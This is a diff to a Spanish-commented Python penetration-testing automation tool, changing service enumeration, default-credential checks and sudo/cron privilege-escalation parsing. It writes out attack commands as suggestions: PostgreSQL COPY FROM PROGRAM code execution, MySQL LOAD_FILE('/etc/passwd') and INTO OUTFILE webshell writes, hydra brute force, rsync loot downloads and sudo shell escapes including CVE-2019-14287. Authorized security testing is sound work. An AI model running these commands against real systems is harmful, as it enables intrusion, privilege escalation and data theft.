@@ -11289,30 +11604,32 @@ _IPMI_VENDOR_MAP = {
 }
 
 
+_IPMI_VENDOR_WORDS = (
+    ("dell", r"\bdell\b|\bidrac\d*\b"),
+    ("hp", r"\bhpe\b|\bhewlett[ -]packard\b|\bhp\b|\bilo ?\d?\b"),
+    ("supermicro", r"supermicro"),
+    ("ibm", r"\bibm\b|\blenovo\b|xclarity"),
+    ("intel", r"\bintel\b"),
+    ("fujitsu", r"\bfujitsu\b|\birmc\w*"),
+    ("oracle", r"\boracle\b|\bilom\b|\bsun\b"),
+    ("hp", r"lights.out"),                         # sin marca: iLO (el de Sun/Oracle ya ha salido arriba)
+)
+# En banners AJENOS solo cuentan nombres propios de un BMC: 'Oracle TNS' o 'Intel' no lo son
+_IPMI_BMC_RX = re.compile(r"\bidrac\d*\b|remote access controller|\bilo ?\d\b|\bhpe?[ -]ilo\b|lights.out|\bilom\b|"
+                          r"\birmc\w*|supermicro|\bimm2?\b|integrated management module|xclarity|"
+                          r"poweredge|openmanage|proliant", re.I)
+
+
 def _ipmi_vendor_from_text(text):
     """Busca en un texto (banner MAC, ipmi-version NSE, whatweb, uname…) la pista del fabricante
     BMC. Devuelve la clave de _IPMI_VENDOR_MAP ('dell', 'hp', 'supermicro', …) o None. Puro."""
     if not text:
         return None
     low = text.lower()
-    # pistas por OUI/marca en texto crudo (prioridad: marca explícita > oui numérico)
-    for key in ("dell", "idrac", "hpe", "hewlett packard", "hewlett-packard", "iLO".lower(),
-                "supermicro", "ibm", "lenovo", "intel", "fujitsu", "irmc", "oracle", "ilom", "sun"):
-        if key in low:
-            if "dell" in key or "idrac" in key:
-                return "dell"
-            if "hp" in key or "hewlett" in key or "ilo" in key:
-                return "hp"
-            if "supermicro" in key:
-                return "supermicro"
-            if "ibm" in key or "lenovo" in key:
-                return "ibm"
-            if "intel" in key:
-                return "intel"
-            if "fujitsu" in key or "irmc" in key:
-                return "fujitsu"
-            if "oracle" in key or "ilom" in key or "sun" in key:
-                return "oracle"
+    # palabra completa: 'intelligent', 'Sunday' o 'pilot' no son marcas
+    for vendor, rx in _IPMI_VENDOR_WORDS:
+        if re.search(rx, low):
+            return vendor
     return None
 
 
@@ -11328,8 +11645,8 @@ def _ipmi_vendor_src(ipmi_text, services):
     parts = [ipmi_text or ""]
     for _p in services or []:
         if isinstance(_p, dict):
-            parts.append(str(_p.get("banner", "") or ""))
-            parts.append(str(_p.get("product", "") or ""))
+            parts += [t for t in (str(_p.get("banner", "") or ""), str(_p.get("product", "") or ""))
+                      if _IPMI_BMC_RX.search(t)]
     return "\n".join(parts)
 
 
@@ -11547,7 +11864,8 @@ def _parse_snmp_loot(snmp_text):
     users = set()
     software = []
     for m in _SNMP_EMAIL_RX.finditer(snmp_text or ""):
-        emails.add(m.group(1).lower())
+        if not re.search(r"@example\.(?:org|com|net)$", m.group(1), re.I):   # sysContact de fábrica: Me <me@example.org>
+            emails.add(m.group(1).lower())
     for m in _SNMP_LANMGR_USER_RX.finditer(snmp_text or ""):
         users.add(m.group(1))
     for m in _SNMP_LANMGR_FALLBACK_RX.finditer(snmp_text or ""):
@@ -14931,6 +15249,25 @@ def _parse_rsync_modules(out):
     return list(dict.fromkeys(mods))
 
 
+def _rsync_list_modules(res, url, mods):
+    """Lista (sin recursión ni descarga) los primeros módulos y marca los nombres sensibles."""
+    for mdl in mods[:5]:
+        cmd = ["rsync", "--list-only", "--timeout=10", f"{url}{mdl}/"]
+        # RSYNC_PASSWORD vacía: un módulo con contraseña falla en vez de preguntar por la terminal
+        rc, out = run_capture(cmd, timeout=30, env={"RSYNC_PASSWORD": ""})
+        _step(res, shlex.join(cmd), rc == 0, out, note=f"contenido del módulo '{mdl}' (solo listado)")
+        if rc != 0:
+            continue
+        names = [t[4] for t in (ln.split(None, 4) for ln in out.splitlines()
+                                if re.match(r"[-dl][rwxsStT-]{9}\s", ln)) if len(t) == 5]
+        hits = [n for n in names if n != "." and _loot_name(n)]
+        if hits:
+            txt = f"rsync módulo {mdl}: nombre(s) interesante(s) — " + ", ".join(sanitize(n) for n in hits[:8])
+            res["findings"].append(("alta", txt))
+            _attach_cmd(res, txt, [f"rsync -a {shlex.quote(f'{url}{mdl}/{n}')} ./loot_rsync/   # descarga"
+                                   for n in hits[:3]])
+
+
 def _parse_finger_users(out):
     """Nombres de usuario de una salida de `finger`: el 1er token de cada fila que parezca
     un login (letra/'_' inicial), saltando la cabecera ('Login  Name  Tty…'), los avisos
@@ -15208,7 +15545,7 @@ def footprint_services(ip, services, host, extra_domain, deep, webs_fp, base=Non
         out.append(fp_subdomains_active(ip, domains, extra_domain, vhost_wordlist or DNS_WORDLIST,
                                         no_vhost_fuzz=no_vhost_fuzz))
         out.append(_f_wb.result())
-        out.append(fp_dns_nameservers(domains, extra_domain, dc_ip=ip))
+        out.append(fp_dns_nameservers(domains, extra_domain, dc_ip=ip, dns_open="dns" in buckets))
     # kerberos se procesa EL ÚLTIMO a propósito (no por número de puerto, que lo pondría
     # antes que smb/ldap): kerbrute userenum es SIEMPRE el último recurso (ver fp_kerberos),
     # así que primero se les da su turno a smb/ldap en esta MISMA Fase 5 — si la sesión
@@ -15264,15 +15601,21 @@ def footprint_services(ip, services, host, extra_domain, deep, webs_fp, base=Non
                     for mdl in mods:
                         r["findings"].append(("media", f"rsync módulo: {mdl}"))
                         r["next"].append(f"rsync -av --list-only {_rsu}{mdl}   # contenido del módulo")
+                    _rsync_list_modules(r, _rsu, mods)
                 else:
                     r["missing"].append("rsync")
                 for lbl, txt in _nse_for(services, host, ("rsync",)):
                     _step(r, f"nmap {lbl}", True, txt, note="módulos rsync que ya enumeró nmap")
                 out.append(r)
+            elif proto == "ike":
+                out.append(fp_generic("ike", "IKE / IPsec", ip, ports, services, host, ("ike",), [
+                    f"sudo ike-scan -M {ip}   # ¿contesta? transforms y vendor ID (no lo lanza palantir)",
+                    f"sudo ike-scan -M -A -Ppsk.txt {ip}   # modo agresivo: identidad y hash PSK (luego psk-crack psk.txt); paso MANUAL",
+                ]))
             elif proto == "mysql":
                 out.append(fp_generic("mysql", "MySQL", ip, ports, services, host, ("mysql",), [
-                    f"mysql -u root -h {ip}   # probar root sin contraseña",
-                    "nmap --script mysql-empty-password,mysql-users,mysql-databases -p3306 " + ip,
+                    _mysql_cmd(ip, "root", ports[0]["port"], password=False) + "   # probar root sin contraseña",
+                    f"nmap --script mysql-empty-password,mysql-users,mysql-databases -p{ports[0]['port']} {ip}",
                     "Si entras: SELECT LOAD_FILE('/etc/passwd');  y  ... INTO OUTFILE  (según secure_file_priv)",
                 ]))
             elif proto == "mssql":
@@ -15314,16 +15657,16 @@ def footprint_services(ip, services, host, extra_domain, deep, webs_fp, base=Non
                 _vendor = _ipmi_vendor_from_text(_vendor_src)
                 if _vendor:
                     _ipmiv_f = (f"IPMI vendor identificado: {_vendor.upper()} ({_IPMI_VENDOR_MAP[_vendor]['note']})")
-                    r["findings"].append(("alta", _ipmiv_f))
+                    r["findings"].append(("info", _ipmiv_f))     # la marca no es una vulnerabilidad
                     _ipmiv_tips = _ipmi_vendor_tips(ip, _vendor)
                     r["next"] += _ipmiv_tips
                     _attach_cmd(r, _ipmiv_f, _ipmiv_tips[:3])
                 out.append(r)
             elif proto == "postgres":
                 out.append(fp_generic("postgres", "PostgreSQL", ip, ports, services, host, (), [
-                    f"psql -h {ip} -U postgres   # probar 'postgres' sin contraseña o postgres/postgres (nxc NO tiene protocolo postgres: la vía es psql)",
+                    _psql_cmd(ip, "postgres", ports[0]["port"]) + "   # probar 'postgres' sin contraseña o postgres/postgres (nxc NO tiene protocolo postgres: la vía es psql)",
                     f"nmap -p{ports[0]['port']} --script pgsql-brute {ip}",
-                    f"psql -h {ip} -U postgres -c \"DROP TABLE IF EXISTS x; CREATE TABLE x(o text); COPY x FROM PROGRAM 'id'; SELECT * FROM x;\"   # RCE si eres superusuario (COPY FROM PROGRAM)",
+                    _psql_cmd(ip, "postgres", ports[0]["port"]) + " -c \"DROP TABLE IF EXISTS x; CREATE TABLE x(o text); COPY x FROM PROGRAM 'id'; SELECT * FROM x;\"   # RCE si eres superusuario (COPY FROM PROGRAM)",
                 ]))
             elif proto == "mongodb":
                 out.append(fp_generic("mongodb", "MongoDB", ip, ports, services, host, ("mongodb",), [
@@ -15333,7 +15676,8 @@ def footprint_services(ip, services, host, extra_domain, deep, webs_fp, base=Non
             elif proto == "telnet":
                 out.append(fp_generic("telnet", "Telnet", ip, ports, services, host, (), [
                     f"telnet {ip} {ports[0]['port']}   # el banner delata fabricante → credenciales por defecto",
-                    f"hydra -C /usr/share/seclists/Passwords/Default-Credentials/telnet-betterdefaultpasslist.txt telnet://{ip}",
+                    "hydra -C /usr/share/seclists/Passwords/Default-Credentials/telnet-betterdefaultpasslist.txt "
+                    + (f"-s {ports[0]['port']} " if ports[0]["port"] != 23 else "") + f"telnet://{ip}",
                 ]))
             elif proto == "elastic":
                 out.append(fp_elastic(ip, ports, services, host, deep))
@@ -15469,6 +15813,16 @@ def _cc_res(proto, title, ports):
 
 
 # ── Verificadores (puros, sin red → testeables en selftest) ──
+def _mysql_gap(res, port, out):
+    """El servidor rechaza el origen (1129/1130) o el TLS (2026/3159), no la contraseña: la credencial
+    queda sin comprobar, no es inválida. Lo apunta y devuelve True. No depende del par probado."""
+    m = re.search(r"ERROR (?:1129|1130|2026|3159)\b[^\n]*", out or "")
+    if m:
+        _add_gap(res, f"MySQL {port}: credenciales sin comprobar, el servidor no acepta esta conexión "
+                      f"({m.group(0).strip()}).")
+    return bool(m)
+
+
 def _mysql_ok(rc, out):
     """Login MySQL confirmado: SELECT 1 devolvió 1 y no hubo 'Access denied'."""
     low = out.lower()
@@ -15612,7 +15966,7 @@ def _cc_nxc(res, nxc, nxc_proto, ip, creds, port=None, domain=None, local_auth=F
             res["findings"].append((_psev, _ccpwn_f))
             # Vincula el comando de uso de ESTA credencial por defecto al hallazgo admin
             # (_attach_cmd), para que quick_wins no injerte el de otra credencial del protocolo.
-            _attach_cmd(res, _ccpwn_f, [_cred_use_cmd(nxc_proto, ip, u, p, port=port)])
+            _attach_cmd(res, _ccpwn_f, [_cred_use_cmd(nxc_proto, ip, u, p, port=port, local_auth=local_auth)])
             if pool is not None and u:
                 _pool_add(pool, u, p, False)
             return (u, p, lbl)
@@ -15675,8 +16029,31 @@ _SSH_ENUM_CMDS = {
     "suid": "find / -xdev -perm -4000 -type f 2>/dev/null",
     "sgid": "find / -xdev -perm -2000 -type f 2>/dev/null",
     "caps": "getcap -r / 2>/dev/null",
-    "cron": "cat /etc/crontab 2>/dev/null; ls -la /etc/cron.d/ 2>/dev/null",
+    "cron": "cat /etc/crontab 2>/dev/null; ls -la /etc/cron.d/ 2>/dev/null; "
+            "for f in /etc/cron.d/*; do echo \"### $f\"; cat \"$f\"; done 2>/dev/null",
 }
+
+
+# Ficheros de /etc/cron.d que traen los paquetes de fábrica
+_CRON_STOCK = {"e2scrub_all", "sysstat", "popularity-contest", "anacron", "mdadm", "php", "certbot", ".placeholder",
+               "0hourly", "raid-check", "zfsutils-linux", "john"}
+
+
+def _cron_own_entries(out):
+    """Trabajos PROPIOS de /etc/crontab y /etc/cron.d (marcados con '### ruta') → ['ruta: línea'].
+    Fuera variables, el listado de ls, los run-parts de fábrica y los ficheros de paquetes. Puro."""
+    src, hits = "/etc/crontab", []
+    for line in (out or "").splitlines():
+        line = line.strip()
+        if line.startswith("### /etc/cron.d/"):        # '### COPIAS' es un comentario del propio crontab
+            src = line[4:]
+            continue
+        if (Path(src).name in _CRON_STOCK
+                or not re.match(r"(@\w+|[\d*]\S*(\s+\S+){4})\s+\S", line)
+                or re.search(r"run-parts\b.*/etc/cron\.(hourly|daily|weekly|monthly)", line)):
+            continue
+        hits.append(f"{src}: {line}")
+    return hits
 
 
 def _ssh_enum_script():
@@ -15698,11 +16075,107 @@ def _split_ssh_enum(out):
     return secs
 
 
-_SUDO_LINE_RE = re.compile(r"^[ \t]*\(([^)]+)\)[ \t]*(NOPASSWD:\s*)?(.+?)[ \t]*$", re.M)
+_SUDO_LINE_RE = re.compile(r"^[ \t]*\(([^)]+)\)[ \t]*(.+?)[ \t]*$", re.M)
+# Lo que sudo -l imprime delante de cada comando: etiquetas (SETENV:, NOEXEC: van ANTES de NOPASSWD:,
+# ver fmtsudoers.c) y opciones tipo CWD=/TIMEOUT=.
+_SUDO_TAG_RE = re.compile(r'(?:([A-Z_]+):|[A-Z_]+=(?:"[^"]*"|\S+))[ \t]*')
 
 
 # sudo aplica la ÚLTIMA regla que case: con '(ALL : ALL) ALL' además, la NOPASSWD puede no mandar.
 _SUDO_LAST_RULE = " (si «(ALL) ALL» va después en sudoers puede pedir contraseña igual: compruébalo con 'sudo -n <bin>')"
+
+
+def _sudo_rules(out):
+    """Comandos de las reglas de 'sudo -l' → [{runas, nopasswd, setenv, cmd, salvo}]. Las etiquetas
+    valen para el comando que las lleva y los siguientes de la misma línea; `salvo`: los '!comando'
+    que le siguen. Solo cuenta lo que empieza por '/', 'sudoedit' o 'ALL' (en un volcado de linPEAS
+    hay otras líneas con '('). Puro."""
+    rules = []
+    for m in _SUDO_LINE_RE.finditer(out or ""):
+        nopasswd = setenv = False
+        line: list = []
+        for tok in re.split(r"(?<!\\),\s*", m.group(2)):
+            while True:
+                t = _SUDO_TAG_RE.match(tok)
+                if not t:
+                    break
+                tag = t.group(1)
+                if tag in ("NOPASSWD", "PASSWD"):
+                    nopasswd = tag == "NOPASSWD"
+                elif tag in ("SETENV", "NOSETENV"):
+                    setenv = tag == "SETENV"
+                tok = tok[t.end():]
+            cmd = re.sub(r"^sha\d+:\S+\s+", "", tok.strip())
+            if cmd == "ALL" or cmd.startswith("/") or cmd.split(" ")[0] == "sudoedit":
+                line.append({"runas": m.group(1).strip(), "nopasswd": nopasswd, "setenv": setenv,
+                             "cmd": cmd, "salvo": []})
+            elif cmd.startswith("!") and line:
+                line[-1]["salvo"].append(cmd[1:].strip())
+        rules += line
+    return rules
+
+
+def _sudo_rule_text(r):
+    return (f"({r['runas']}) " + ("SETENV: " if r["setenv"] else "") + r["cmd"]
+            + (f" salvo {', '.join(r['salvo'])}" if r["salvo"] else ""))
+
+
+def _sudo_as(r):
+    """(opciones para sudo, ¿da root?) según el '(usuario:grupo)' de la regla. Puro."""
+    users = [u.strip() for u in r["runas"].split(":")[0].split(",") if u.strip()]
+    if any(u in ("!root", "!#0") for u in users):
+        return "-u#-1 ", False                     # CVE-2019-14287: root solo con sudo < 1.8.28
+    if not users or any(u in ("ALL", "root", "#0") for u in users):
+        return "", True
+    return f"-u {shlex.quote(users[0])} ", False
+
+
+def _sudo_all(rules, nopasswd):
+    """La mejor regla ALL (antes la que da root) → (orden para abrir shell, ¿da root?, matiz) o None. Puro."""
+    found = [r for r in rules if r["cmd"] == "ALL" and r["nopasswd"] is nopasswd]
+    if not found:
+        return None
+    r = next((x for x in found if _sudo_as(x)[1]), found[0])
+    opts, root = _sudo_as(r)
+    note = "" if root else f" — pero como «{r['runas']}», no como root"
+    if opts == "-u#-1 ":
+        note += " (con sudo < 1.8.28 sí: CVE-2019-14287)"
+    # un '!/bin/sh' solo veta la shell llamada por su nombre: a través de env no
+    shell = "env /bin/sh" if any(x.split()[0].endswith("sh") for x in r["salvo"] if x) else "/bin/sh"
+    return f"sudo {opts}{shell}", root, note + (f" — salvo {', '.join(r['salvo'])}" if r["salvo"] else "")
+
+
+def _sudo_nopasswd_steps(rules):
+    """Un comando por binario NOPASSWD concreto (GTFOBins), con el usuario que permite su regla. Puro."""
+    steps = {}
+    for r in rules:
+        b = _sudo_bin(r["cmd"])
+        if not r["nopasswd"] or r["cmd"] == "ALL" or b in steps:
+            continue
+        opts, _root = _sudo_as(r)
+        hint = _GTFOBINS_SUDO_HINT.get(b)
+        if b == "sudoedit":
+            steps[b] = f"{_sudo_line(r)}   # edita el fichero de la regla (mira también la versión: CVE-2023-22809)"
+        elif hint:
+            steps[b] = hint.replace("sudo ", "sudo " + opts, 1)
+        elif not re.match(r"/(?:usr/(?:local/)?)?s?bin/", r["cmd"]):      # propio: no está en GTFOBins
+            steps[b] = f"ls -l {r['cmd'].split()[0]}; {_sudo_line(r)}   # ¿puedes modificarlo, o lo que ejecuta?"
+        else:
+            steps[b] = f"https://gtfobins.github.io/gtfobins/{b}/#sudo" + (f"   # con 'sudo {opts}…'" if opts else "")
+    return list(steps.values())
+
+
+def _sudo_line(r):
+    """La regla como orden: 'sudo [-u X] /ruta args' o 'sudoedit [-u X] fichero'. Puro."""
+    opts = _sudo_as(r)[0]
+    if _sudo_bin(r["cmd"]) == "sudoedit":
+        return f"sudoedit {opts}{r['cmd'][len('sudoedit'):].strip() or 'FICHERO'}"
+    return f"sudo {opts}{r['cmd']}"
+
+
+def _sudo_bin(cmd):
+    exe = cmd.split()[0]
+    return Path(exe).name if exe.startswith("/") else exe
 
 
 def _parse_sudo_l(out):
@@ -15710,22 +16183,27 @@ def _parse_sudo_l(out):
     Deliberadamente laxo (hay muchos formatos de sudoers): si no reconoce nada, devuelve
     todo en False/[] y el operador sigue viendo la salida CRUDA en el paso — nunca se
     pierde información, solo se deja de enriquecer con un hallazgo estructurado."""
-    all_nopasswd = all_pw = False
-    bins = []
-    for m in _SUDO_LINE_RE.finditer(out or ""):
-        nopasswd = bool(m.group(2))
-        cmds = m.group(3).strip()
-        if cmds == "ALL":
-            if nopasswd:
-                all_nopasswd = True
-            else:
-                all_pw = True
-        elif nopasswd:
-            for tok in re.split(r",\s*", cmds):
-                tok = tok.strip().split()[0] if tok.strip() else ""
-                if tok.startswith("/"):
-                    bins.append(Path(tok).name)
-    return all_nopasswd, all_pw, sorted(set(bins))
+    rules = _sudo_rules(out)
+    all_nopasswd = any(r["cmd"] == "ALL" and r["nopasswd"] for r in rules)
+    all_pw = any(r["cmd"] == "ALL" and not r["nopasswd"] for r in rules)
+    bins = {_sudo_bin(r["cmd"]) for r in rules if r["nopasswd"] and r["cmd"] != "ALL"}
+    return all_nopasswd, all_pw, sorted(bins)
+
+
+def _sudo_pw_rules(out, dump=False):
+    """Reglas de comandos CONCRETOS que piden contraseña. Si está la cabecera de 'sudo -l', solo
+    las que van debajo de ella; en un volcado (`dump`) sin cabecera, ninguna: no son de sudo. Puro."""
+    text = out or ""
+    heads = [m.end() for m in re.finditer(r"may run the following commands[^\n]*\n", text)]
+    if dump and not heads:
+        return []
+    if heads:
+        blocks = []
+        for h in heads:
+            blk = re.match(r"(?:[ \t]*\([^\n]*(?:\n|$))*", text[h:])
+            blocks.append(blk.group(0))
+        text = "".join(blocks)
+    return [r for r in _sudo_rules(text) if not r["nopasswd"] and r["cmd"] != "ALL"]
 
 
 # SUID/SGID de FÁBRICA (Debian/Ubuntu/RHEL/Arch confirmados) — cualquier basename que NO esté
@@ -15737,11 +16215,16 @@ _SUID_BASELINE = {
     "vmware-user-suid-wrapper", "ssh-keysign", "unix_chkpwd", "utempter", "Xorg.wrap",
     "dbus-daemon-launch-helper", "polkit-agent-helper-1", "crontab", "at", "write", "wall",
     "expiry", "newuidmap", "newgidmap", "pt_chown", "arping",
+    # Ubuntu/Debian sin tocar
+    "snap-confine", "dmcrypt-get-device", "pam_extrausers_chkpwd", "bsd-write", "ssh-agent",
+    "mlocate", "plocate", "dotlockfile",
 }
 
 
 def _suid_interesting(paths_out):
-    return [p for p in (paths_out or "").splitlines() if p.strip() and Path(p.strip()).name not in _SUID_BASELINE]
+    # lo que cuelga de /snap/ es de la imagen del snap, no del sistema
+    return [p for p in (paths_out or "").splitlines() if p.strip() and not p.strip().startswith("/snap/")
+            and Path(p.strip()).name not in _SUID_BASELINE]
 
 
 _DANGEROUS_CAPS = ("cap_setuid", "cap_setgid", "cap_dac_override", "cap_dac_read_search",
@@ -15936,32 +16419,48 @@ def _ssh_post_enum(res, ip, port, user, password):
             res["next"].append(f"{hint}   # grupo «{grp}» confirmado por 'groups' arriba")
 
     sudo_raw = secs.get("sudo", "")
+    rules = _sudo_rules(sudo_raw)
     all_nopasswd, all_pw, sudo_bins = _parse_sudo_l(sudo_raw)
-    if all_nopasswd:
-        _na_f = f"SSH ({user}): sudo SIN contraseña para TODOS los comandos (NOPASSWD: ALL)"
-        res["findings"].append(("critica", _na_f))
-        _na_cmd = f"ssh {user}@{ip} -p {port} 'sudo /bin/sh'   # NOPASSWD: ALL confirmado por sudo -l"
+    np_all, pw_all = _sudo_all(rules, True), _sudo_all(rules, False)
+    np_root, pw_root = bool(np_all and np_all[1]), bool(pw_all and pw_all[1])
+    _setenv = (" · con SETENV puedes pasarle LD_PRELOAD/PYTHONPATH" if any(r["setenv"] for r in rules) else "")
+    if np_all:
+        _na_f = f"SSH ({user}): sudo SIN contraseña para TODOS los comandos (NOPASSWD: ALL)" + np_all[2]
+        res["findings"].append(("critica" if np_root else "alta", _na_f))
+        _na_cmd = f"ssh {user}@{ip} -p {port} {shlex.quote(np_all[0])}   # NOPASSWD: ALL confirmado por sudo -l"
         res["next"].append(_na_cmd)
         _attach_cmd(res, _na_f, [_na_cmd])
-    if sudo_bins and not all_nopasswd:
+    if sudo_bins and not np_root:
         shown_bins = ", ".join(sudo_bins[:8]) + (" …" if len(sudo_bins) > 8 else "")
+        _np_rules = [r for r in rules if r["nopasswd"] and r["cmd"] != "ALL"]
         _sb_f = (f"SSH ({user}): sudo NOPASSWD en binario(s) concreto(s) — {shown_bins}"
-                 + (_SUDO_LAST_RULE if all_pw else ""))
+                 + " · regla(s): " + "; ".join(_sudo_rule_text(r) for r in _np_rules[:4])
+                 + _setenv + (_SUDO_LAST_RULE if all_pw else ""))
         res["findings"].append(("alta", _sb_f))
-        _sb_cmds = []
-        for b in sudo_bins[:8]:
-            _c = (f"{_GTFOBINS_SUDO_HINT[b]}   # NOPASSWD confirmado por sudo -l" if b in _GTFOBINS_SUDO_HINT
-                  else f"https://gtfobins.github.io/gtfobins/{b}/#sudo   # NOPASSWD confirmado por sudo -l")
-            res["next"].append(_c)
-            _sb_cmds.append(_c)
+        _sb_cmds = [f"{_c}   # NOPASSWD confirmado por sudo -l" for _c in _sudo_nopasswd_steps(rules)[:8]]
+        res["next"] += _sb_cmds
         _attach_cmd(res, _sb_f, _sb_cmds[:3])
-    if all_pw and not all_nopasswd:
-        _ap_f = (f"SSH ({user}): sudo para TODOS los comandos — probablemente la misma "
+    if pw_all and not np_root:
+        _ap_f = (f"SSH ({user}): sudo para TODOS los comandos{pw_all[2]} — probablemente la misma "
             f"contraseña que «{user}» ya usa para SSH")
-        res["findings"].append(("critica", _ap_f))
-        _ap_cmd = f"ssh {user}@{ip} -p {port} -t 'sudo /bin/sh'   # pide contraseña, prueba la de SSH"
+        res["findings"].append(("critica" if pw_root else "alta", _ap_f))
+        _ap_cmd = f"ssh {user}@{ip} -p {port} -t {shlex.quote(pw_all[0])}   # pide contraseña, prueba la de SSH"
         res["next"].append(_ap_cmd)
         _attach_cmd(res, _ap_f, [_ap_cmd])
+    pw_rules = [] if (np_root or pw_root) else _sudo_pw_rules(sudo_raw)
+    if pw_rules:
+        _pr_f = (f"SSH ({user}): sudo con la contraseña conocida en: "
+                 + "; ".join(_sudo_rule_text(r) for r in pw_rules[:6]) + _setenv)
+        res["findings"].append(("alta", _pr_f))
+        _pr_cmds = [f"ssh {user}@{ip} -p {port} -t {shlex.quote(_sudo_line(r))}   # pide la contraseña de SSH; "
+                    f"abusos: gtfobins.github.io ({_sudo_bin(r['cmd'])})" for r in pw_rules[:6]]
+        res["next"] += _pr_cmds
+        _attach_cmd(res, _pr_f, _pr_cmds[:3])
+    # hay reglas listadas pero ninguna reconocida: se enseñan tal cual
+    _listed = re.search(r"may run the following commands[^\n]*\n((?:[ \t]+\S[^\n]*(?:\n|$))+)", sudo_raw)
+    if _listed and not rules:
+        res["findings"].append(("media", f"SSH ({user}): regla(s) de sudo sin interpretar — "
+                                + "; ".join(x.strip() for x in _listed.group(1).splitlines()[:4])))
     if not (all_nopasswd or all_pw or sudo_bins) and re.search(r"must have a tty|a password is required|no tty present", sudo_raw, re.I):
         res["findings"].append(("info", f"SSH ({user}): «sudo -l» no se pudo listar sin tty (sudoers con "
             f"requiretty) — pruébalo a mano: ssh {user}@{ip} -p {port} -t 'sudo -l'"))
@@ -15995,10 +16494,11 @@ def _ssh_post_enum(res, ip, port, user, password):
             _cap_cmds.append(_cc)
         _attach_cmd(res, _cap_f, _cap_cmds[:3])
 
-    cron_lines = [l for l in secs.get("cron", "").splitlines() if l.strip() and not l.strip().startswith("#")]
+    cron_lines = _cron_own_entries(secs.get("cron", ""))
     if cron_lines:
         res["findings"].append(("media", f"SSH ({user}): crontab/cron.d con entrada(s) propias — revisa si algún "
-            "script referenciado es escribible por ti (privesc clásico: cron de root ejecuta un script tuyo)"))
+            "script referenciado es escribible por ti (privesc clásico: cron de root ejecuta un script tuyo): "
+            + " | ".join(cron_lines[:4]) + (" …" if len(cron_lines) > 4 else "")))
 
     # Versión de kernel/sudo/polkit — dato que nmap NUNCA podría ver (viene de DENTRO del
     # objetivo). Kernel → linux-exploit-suggester EN LOCAL (base curada, ver _kernel_exploit_
@@ -16163,7 +16663,7 @@ def cc_mysql(ip, ports, deep, domain=None, pool=None):
     res = _cc_res("mysql", "MySQL", [p["port"] for p in ports])
     if not have("mysql"):
         res["missing"].append("mysql (mariadb-client)")
-        res["next"].append(f"nmap -p3306 --script mysql-empty-password {ip}")
+        res["next"].append(f"nmap -p{_pick_port(ports, 3306)} --script mysql-empty-password {ip}")
         return res
     for p in ports:
         port = p["port"]
@@ -16178,10 +16678,12 @@ def cc_mysql(ip, ports, deep, domain=None, pool=None):
             shown = shlex.join(cmd) + _env_pw_note("MYSQL_PWD", pw)
             _step(res, shown, ok, out,
                   note=f"probar {lbl} y CONFIRMAR con SELECT 1 (no basta con conectar)")
+            if _mysql_gap(res, port, out):
+                break
             if ok:
                 _mysqldc_f = f"MySQL {port}: acceso con credencial por defecto {lbl} (confirmado con SELECT 1)"
                 res["findings"].append(("critica", _mysqldc_f))
-                _mysqldc_cmd = f"mysql -h {ip} -u {u} -p   # SHOW DATABASES; y, según secure_file_priv, LOAD_FILE()/INTO OUTFILE"
+                _mysqldc_cmd = _mysql_cmd(ip, u, port) + "   # SHOW DATABASES; y, según secure_file_priv, LOAD_FILE()/INTO OUTFILE"
                 res["next"].append(_mysqldc_cmd)
                 _attach_cmd(res, _mysqldc_f, [_mysqldc_cmd])
                 if pool is not None:
@@ -16195,7 +16697,7 @@ def cc_postgres(ip, ports, deep, domain=None, pool=None):
     res = _cc_res("postgres", "PostgreSQL", [p["port"] for p in ports])
     if not have("psql"):
         res["missing"].append("psql (postgresql-client)")
-        res["next"].append(f"nmap -p5432 --script pgsql-brute {ip}")
+        res["next"].append(f"nmap -p{_pick_port(ports, 5432)} --script pgsql-brute {ip}")
         return res
     for p in ports:
         port = p["port"]
@@ -16210,8 +16712,8 @@ def cc_postgres(ip, ports, deep, domain=None, pool=None):
             if ok:
                 _pgdc_f = f"PostgreSQL {port}: acceso con credencial por defecto {lbl} (confirmado)"
                 res["findings"].append(("critica", _pgdc_f))
-                _pgdc_cmd = f"psql -h {ip} -U {u}   # \\l lista bases; \\du busca un rol 'Superuser'"
-                _pg_rce = (f"psql -h {ip} -U {u} -c \"DROP TABLE IF EXISTS x; CREATE TABLE x(o text); "
+                _pgdc_cmd = _psql_cmd(ip, u, port) + "   # \\l lista bases; \\du busca un rol 'Superuser'"
+                _pg_rce = (_psql_cmd(ip, u, port) + " -c \"DROP TABLE IF EXISTS x; CREATE TABLE x(o text); "
                            "COPY x FROM PROGRAM 'id'; SELECT * FROM x;\"   # RCE si eres superusuario (COPY FROM PROGRAM)")
                 res["next"] += [_pgdc_cmd, _pg_rce]
                 _attach_cmd(res, _pgdc_f, [_pgdc_cmd, _pg_rce])
@@ -16299,7 +16801,7 @@ def _db_enum_mysql(res, ip, port, user, password):
     # FILE habilita LOAD_FILE()/INTO OUTFILE; ALL/SUPER es control total. SHOW GRANTS no modifica nada.
     rcp, outp = run_capture(base_cmd + ["SHOW GRANTS"], timeout=20, env={"MYSQL_PWD": password}, quiet=True)
     if rcp == 0 and outp.strip():
-        _step(res, f"mysql -h {ip} -u {user} -e 'SHOW GRANTS'{_env_pw_note('MYSQL_PWD', password)}", True, outp,
+        _step(res, f"mysql -h {ip} -P {port} -u {user} -e 'SHOW GRANTS'{_env_pw_note('MYSQL_PWD', password)}", True, outp,
               note="privilegios de la credencial: FILE → LOAD_FILE()/INTO OUTFILE; ALL/SUPER → control total")
         _privs = [k for k in ("ALL PRIVILEGES", "FILE", "SUPER") if k in outp.upper()]
         if _privs:
@@ -16307,7 +16809,7 @@ def _db_enum_mysql(res, ip, port, user, password):
                                     "FILE habilita lectura/escritura de ficheros (LOAD_FILE/INTO OUTFILE, según secure_file_priv); confírmalo")
             res["findings"].append(("alta", _myfile_f))
             _attach_cmd(res, _myfile_f, [
-                f"mysql -h {ip} -u {user} -p -e \"SELECT @@secure_file_priv; SELECT LOAD_FILE('/etc/passwd')\""
+                _mysql_cmd(ip, user, port) + " -e \"SELECT @@secure_file_priv; SELECT LOAD_FILE('/etc/passwd')\""
                 "   # FILE: lee ficheros; si secure_file_priv lo permite, 'INTO OUTFILE /var/www/html/sh.php' para webshell"])
     q = ("SELECT table_schema, table_name FROM information_schema.tables "
          "WHERE table_schema NOT IN ('information_schema','mysql','performance_schema','sys') "
@@ -16332,7 +16834,7 @@ def _db_enum_postgres(res, ip, port, user, password):
         return run_capture(["psql", "-h", ip, "-p", str(port), "-U", user, "-w", "-t", "-A",
                             "-c", q, db], timeout=30, env=env, quiet=True)
     rc, out = _psql("postgres", "SELECT datname FROM pg_database WHERE datistemplate=false")
